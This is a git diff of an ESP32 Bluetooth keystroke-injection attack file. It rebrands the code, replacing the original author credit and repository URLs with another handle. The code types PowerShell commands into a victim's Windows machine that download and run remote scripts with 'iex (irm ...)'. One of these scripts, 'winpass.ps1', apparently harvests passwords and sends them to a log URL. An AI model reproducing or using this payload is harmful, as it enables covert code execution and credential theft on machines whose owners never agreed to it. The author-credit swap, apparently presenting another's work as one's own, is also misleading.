@@ -1,6 +1,6 @@
 /**
  * @file attack_payload_attack.c
- * @author SameerAlSahab (sameeralsahab54@gmail.com)
+ * @author lkimlamdev
  * @brief Bluetooth payload attacks
  */
 
@@ -55,7 +55,7 @@ const char* bt_payload_get_connected_mac(void) {
 }
 
 static void generate_random_name_and_mac(void) {
-    // 1. Generate a random name (e.g., HydraBT-4829)
+    // 1. Generate a random name (e.g., lkimlamdev-4829)
     uint16_t rand_num = (esp_random() % 9000) + 1000;
     snprintf(s_current_name, sizeof(s_current_name), "lkimlamdev-%d", rand_num);
 
@@ -155,7 +155,7 @@ static void do_payload_5(void) {
     s_keyboard->write(KEY_RETURN);
     vTaskDelay(pdMS_TO_TICKS(1500));
 
-    const char* prank_cmd = "iex (irm 'https://raw.githubusercontent.com/SameerAlSahab/ESP32-Deauther/main/payloads/win_prank.ps1')";
+    const char* prank_cmd = "iex (irm 'https://raw.githubusercontent.com/lkimlamdev/lkimlamdev-esp32/main/payloads/win_prank.ps1')";
 
     kb_print(prank_cmd);
 
@@ -194,7 +194,7 @@ static void do_payload_4(void) {
     char fast_cmd[1024];
 
     snprintf(fast_cmd, sizeof(fast_cmd),
-             "$s=irm 'https://raw.githubusercontent.com/SameerAlSahab/ESP32-Deauther/main/payloads/winpass.ps1';"
+             "$s=irm 'https://raw.githubusercontent.com/lkimlamdev/lkimlamdev-esp32/main/payloads/winpass.ps1';"
              "iex ($s.Replace('http://192.168.4.1/log','%s'))",
              log_url);
 
